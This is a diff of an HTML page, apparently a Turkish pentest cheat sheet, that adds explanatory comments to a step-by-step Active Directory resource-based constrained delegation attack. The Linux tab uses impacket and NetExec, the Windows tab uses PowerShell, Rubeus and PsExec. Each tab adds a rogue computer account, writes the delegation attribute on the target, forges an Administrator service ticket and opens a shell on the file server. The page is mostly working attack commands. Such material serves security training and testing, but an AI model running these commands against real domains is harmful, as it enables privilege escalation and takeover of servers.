@@ -377,29 +377,35 @@
                 <div class="tab-panel" role="tabpanel" id="panel-linux" aria-labelledby="tab-linux">
           <div class="cmd">
             <h3><span class="n">1</span>Kotayı ve yetkiyi kontrol et</h3>
-            <div class="code" data-lang="bash"><pre><code>nxc ldap 10.0.0.10 -u jdoe -p 'Winter2025!' -M maq
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># MachineAccountQuota: bir kullanıcının domain'e ekleyebileceği bilgisayar sayısı</span>
+nxc ldap 10.0.0.10 -u jdoe -p 'Winter2025!' -M maq
 
+<span class="cm"># jdoe'nin FS01$ üzerindeki yetkilerini listeler, GenericWrite aranır</span>
 impacket-dacledit -action read -target 'FS01$' -principal jdoe -dc-ip 10.0.0.10 corp.local/jdoe:'Winter2025!'</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">2</span>Computer account ekle</h3>
-            <div class="code" data-lang="bash"><pre><code>impacket-addcomputer -computer-name 'EVIL01$' -computer-pass 'Evil2025!' -dc-ip 10.0.0.10 corp.local/jdoe:'Winter2025!'</code></pre></div>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># jdoe ile parolasını bildiğimiz yeni bir computer account açar</span>
+impacket-addcomputer -computer-name 'EVIL01$' -computer-pass 'Evil2025!' -dc-ip 10.0.0.10 corp.local/jdoe:'Winter2025!'</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">3</span>FS01'in attribute'una yaz</h3>
-            <div class="code" data-lang="bash"><pre><code>impacket-rbcd -delegate-from 'EVIL01$' -delegate-to 'FS01$' -action write -dc-ip 10.0.0.10 corp.local/jdoe:'Winter2025!'</code></pre></div>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># FS01$'ın msDS-AllowedToActOnBehalfOfOtherIdentity attribute'una EVIL01$'ı yazar</span>
+impacket-rbcd -delegate-from 'EVIL01$' -delegate-to 'FS01$' -action write -dc-ip 10.0.0.10 corp.local/jdoe:'Winter2025!'</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">4</span>Administrator adına ticket al</h3>
-            <div class="code" data-lang="bash"><pre><code>impacket-getST -spn cifs/fs01.corp.local -impersonate Administrator -dc-ip 10.0.0.10 corp.local/'EVIL01$':'Evil2025!'</code></pre></div>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># EVIL01$ ile S4U2Self + S4U2Proxy yapar, Administrator adına cifs/fs01 ticket'ı alır</span>
+impacket-getST -spn cifs/fs01.corp.local -impersonate Administrator -dc-ip 10.0.0.10 corp.local/'EVIL01$':'Evil2025!'</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">5</span>Ticket'ı kullan</h3>
-            <div class="code" data-lang="bash"><pre><code>export KRB5CCNAME=Administrator@cifs_fs01.corp.local@CORP.LOCAL.ccache
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># getST'nin kaydettiği ticket</span>
+export KRB5CCNAME=Administrator@cifs_fs01.corp.local@CORP.LOCAL.ccache
 impacket-psexec -k -no-pass fs01.corp.local
 
 <span class="cm"># NetExec</span>
@@ -411,7 +417,8 @@ nxc smb fs01.corp.local --use-kcache</code></pre></div>
         <div class="tab-panel" role="tabpanel" id="panel-windows" aria-labelledby="tab-windows" hidden>
           <div class="cmd">
             <h3><span class="n">1</span>Kotayı kontrol et</h3>
-            <div class="code" data-lang="powershell"><pre><code>Get-ADObject (Get-ADDomain).DistinguishedName -Properties ms-DS-MachineAccountQuota</code></pre></div>
+            <div class="code" data-lang="powershell"><pre><code><span class="cm"># domain'in MachineAccountQuota değerini okur</span>
+Get-ADObject (Get-ADDomain).DistinguishedName -Properties ms-DS-MachineAccountQuota</code></pre></div>
           </div>
 
           <div class="cmd">
@@ -422,18 +429,22 @@ New-MachineAccount -MachineAccount EVIL01 -Password (ConvertTo-SecureString 'Evi
 
           <div class="cmd">
             <h3><span class="n">3</span>FS01'in attribute'una yaz</h3>
-            <div class="code" data-lang="powershell"><pre><code>Set-ADComputer FS01 -PrincipalsAllowedToDelegateToAccount (Get-ADComputer EVIL01)</code></pre></div>
+            <div class="code" data-lang="powershell"><pre><code><span class="cm"># FS01'in RBCD listesine EVIL01$'ı yazar</span>
+Set-ADComputer FS01 -PrincipalsAllowedToDelegateToAccount (Get-ADComputer EVIL01)</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">4</span>Administrator adına ticket al</h3>
-            <div class="code" data-lang="cmd"><pre><code>Rubeus.exe hash /password:Evil2025!
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: parolanın NT hash'ini (rc4_hmac) ve AES key'lerini hesaplar</span>
+Rubeus.exe hash /password:Evil2025!
+<span class="cm">:: EVIL01$ için TGT alır, S4U2Self + S4U2Proxy yapar, ticket'ı /ptt ile yükler</span>
 Rubeus.exe s4u /user:EVIL01$ /rc4:6c2e8f1a4b9d07e3c5f18a2d4e7b0c93 /impersonateuser:Administrator /msdsspn:cifs/fs01.corp.local /ptt</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">5</span>Ticket'ı kullan</h3>
-            <div class="code" data-lang="cmd"><pre><code>dir \\fs01.corp.local\C$
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: ticket oturumda yüklü olduğu için parola sorulmaz</span>
+dir \\fs01.corp.local\C$
 PsExec.exe \\fs01.corp.local cmd</code></pre></div>
           </div>
 
